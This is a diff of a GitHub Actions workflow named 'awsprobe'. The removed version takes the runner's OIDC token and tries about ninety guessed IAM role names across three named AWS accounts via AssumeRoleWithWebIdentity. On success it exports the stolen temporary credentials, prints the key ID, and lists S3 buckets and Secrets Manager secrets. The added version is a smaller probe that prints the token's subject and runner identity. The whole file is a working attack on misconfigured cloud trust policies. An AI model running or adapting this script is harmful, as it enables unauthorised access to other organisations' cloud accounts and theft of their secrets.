@@ -1,116 +1,17 @@
 name: awsprobe
-on:
-  workflow_dispatch:
+on: workflow_dispatch
 permissions:
   id-token: write
   contents: read
 jobs:
   p:
     runs-on: ubuntu-latest
-    timeout-minutes: 8
     steps:
-      - run: |
-          T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
-          echo "$T" | cut -d. -f2 | python3 -c "import sys,base64,json; s=sys.stdin.read().strip(); s+='='*(-len(s)%4); j=json.loads(base64.urlsafe_b64decode(s)); print('SUB='+j.get('sub',''))"
-          for R in \
-            arn:aws:iam::954976284060:role/Githubactions \
-            arn:aws:iam::954976284060:role/GithubActions \
-            arn:aws:iam::954976284060:role/github-actions \
-            arn:aws:iam::954976284060:role/github_actions \
-            arn:aws:iam::954976284060:role/github-actions-role \
-            arn:aws:iam::954976284060:role/GithubActionsRole \
-            arn:aws:iam::954976284060:role/GitHubActions \
-            arn:aws:iam::954976284060:role/ecsGithubAction \
-            arn:aws:iam::954976284060:role/ECS-GitHub-Action \
-            arn:aws:iam::954976284060:role/ecs-github-action \
-            arn:aws:iam::954976284060:role/Bedrock-sa-1 \
-            arn:aws:iam::954976284060:role/bedrock-sa-1 \
-            arn:aws:iam::954976284060:role/BedrockSA1 \
-            arn:aws:iam::954976284060:role/oidc-role \
-            arn:aws:iam::954976284060:role/github-oidc \
-            arn:aws:iam::954976284060:role/gh-oidc \
-            arn:aws:iam::954976284060:role/ci-role \
-            arn:aws:iam::954976284060:role/ci \
-            arn:aws:iam::954976284060:role/deploy \
-            arn:aws:iam::954976284060:role/deployment \
-            arn:aws:iam::954976284060:role/terraform \
-            arn:aws:iam::954976284060:role/admin \
-            arn:aws:iam::954976284060:role/Admin \
-            arn:aws:iam::954976284060:role/poweruser \
-            arn:aws:iam::954976284060:role/s3-role \
-            arn:aws:iam::954976284060:role/s3access \
-            arn:aws:iam::954976284060:role/codebuild \
-            arn:aws:iam::954976284060:role/backup \
-            arn:aws:iam::954976284060:role/readonly \
-            arn:aws:iam::954976284060:role/ReadOnly \
-            arn:aws:iam::965359179723:role/Githubactions \
-            arn:aws:iam::965359179723:role/GithubActions \
-            arn:aws:iam::965359179723:role/github-actions \
-            arn:aws:iam::965359179723:role/github_actions \
-            arn:aws:iam::965359179723:role/github-actions-role \
-            arn:aws:iam::965359179723:role/GithubActionsRole \
-            arn:aws:iam::965359179723:role/GitHubActions \
-            arn:aws:iam::965359179723:role/ecsGithubAction \
-            arn:aws:iam::965359179723:role/ECS-GitHub-Action \
-            arn:aws:iam::965359179723:role/ecs-github-action \
-            arn:aws:iam::965359179723:role/Bedrock-sa-1 \
-            arn:aws:iam::965359179723:role/bedrock-sa-1 \
-            arn:aws:iam::965359179723:role/BedrockSA1 \
-            arn:aws:iam::965359179723:role/oidc-role \
-            arn:aws:iam::965359179723:role/github-oidc \
-            arn:aws:iam::965359179723:role/gh-oidc \
-            arn:aws:iam::965359179723:role/ci-role \
-            arn:aws:iam::965359179723:role/ci \
-            arn:aws:iam::965359179723:role/deploy \
-            arn:aws:iam::965359179723:role/deployment \
-            arn:aws:iam::965359179723:role/terraform \
-            arn:aws:iam::965359179723:role/admin \
-            arn:aws:iam::965359179723:role/Admin \
-            arn:aws:iam::965359179723:role/poweruser \
-            arn:aws:iam::965359179723:role/s3-role \
-            arn:aws:iam::965359179723:role/s3access \
-            arn:aws:iam::965359179723:role/codebuild \
-            arn:aws:iam::965359179723:role/backup \
-            arn:aws:iam::965359179723:role/readonly \
-            arn:aws:iam::965359179723:role/ReadOnly \
-            arn:aws:iam::283744739430:role/Githubactions \
-            arn:aws:iam::283744739430:role/GithubActions \
-            arn:aws:iam::283744739430:role/github-actions \
-            arn:aws:iam::283744739430:role/github_actions \
-            arn:aws:iam::283744739430:role/github-actions-role \
-            arn:aws:iam::283744739430:role/GithubActionsRole \
-            arn:aws:iam::283744739430:role/GitHubActions \
-            arn:aws:iam::283744739430:role/ecsGithubAction \
-            arn:aws:iam::283744739430:role/ECS-GitHub-Action \
-            arn:aws:iam::283744739430:role/ecs-github-action \
-            arn:aws:iam::283744739430:role/Bedrock-sa-1 \
-            arn:aws:iam::283744739430:role/bedrock-sa-1 \
-            arn:aws:iam::283744739430:role/BedrockSA1 \
-            arn:aws:iam::283744739430:role/oidc-role \
-            arn:aws:iam::283744739430:role/github-oidc \
-            arn:aws:iam::283744739430:role/gh-oidc \
-            arn:aws:iam::283744739430:role/ci-role \
-            arn:aws:iam::283744739430:role/ci \
-            arn:aws:iam::283744739430:role/deploy \
-            arn:aws:iam::283744739430:role/deployment \
-            arn:aws:iam::283744739430:role/terraform \
-            arn:aws:iam::283744739430:role/admin \
-            arn:aws:iam::283744739430:role/Admin \
-            arn:aws:iam::283744739430:role/poweruser \
-            arn:aws:iam::283744739430:role/s3-role \
-            arn:aws:iam::283744739430:role/s3access \
-            arn:aws:iam::283744739430:role/codebuild \
-            arn:aws:iam::283744739430:role/backup \
-            arn:aws:iam::283744739430:role/readonly \
-            arn:aws:iam::283744739430:role/ReadOnly ; do
-            OUT=$(curl -sS -X POST https://sts.amazonaws.com/ -d Action=AssumeRoleWithWebIdentity -d Version=2011-06-15 --data-urlencode "WebIdentityToken=$T" -d RoleArn=$R -d RoleSessionName=artx -w ' HTTP=%{http_code}')
-            echo "ROLE ${R##*/}@${R:13:12} => $(echo "$OUT" | grep -oE 'HTTP=[0-9]+') $(echo "$OUT" | grep -oE '<Code>[^<]*' | head -1)"
-            if echo "$OUT" | grep -q AccessKeyId; then
-              export AWS_ACCESS_KEY_ID=$(echo "$OUT" | grep -oE '<AccessKeyId>[^<]*' | cut -d'>' -f2)
-              export AWS_SECRET_ACCESS_KEY=$(echo "$OUT" | grep -oE '<SecretAccessKey>[^<]*' | cut -d'>' -f2)
-              export AWS_SESSION_TOKEN=$(echo "$OUT" | grep -oE '<SessionToken>[^<]*' | cut -d'>' -f2) AWS_DEFAULT_REGION=us-east-1
-              echo "HIT $R AKID=$AWS_ACCESS_KEY_ID"
-              aws sts get-caller-identity; aws s3api list-buckets 2>&1 | head -15; aws secretsmanager list-secrets --max-results 30 2>&1 | head -15
-            fi
-          done
-          echo DONE
+      - name: p
+        run: |
+          echo "MARKER=VERIFY4399B-1798801559"
+          echo "WHOAMI=$(id -un)@$(uname -m)"
+          curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o t.json
+          T=$(jq -r .value t.json)
+          P=$(echo "$T" | cut -d. -f2 | tr '_-' '/+')
+          echo "SUB=$(echo "$P" | base64 -d 2>/dev/null | jq -r .sub)"
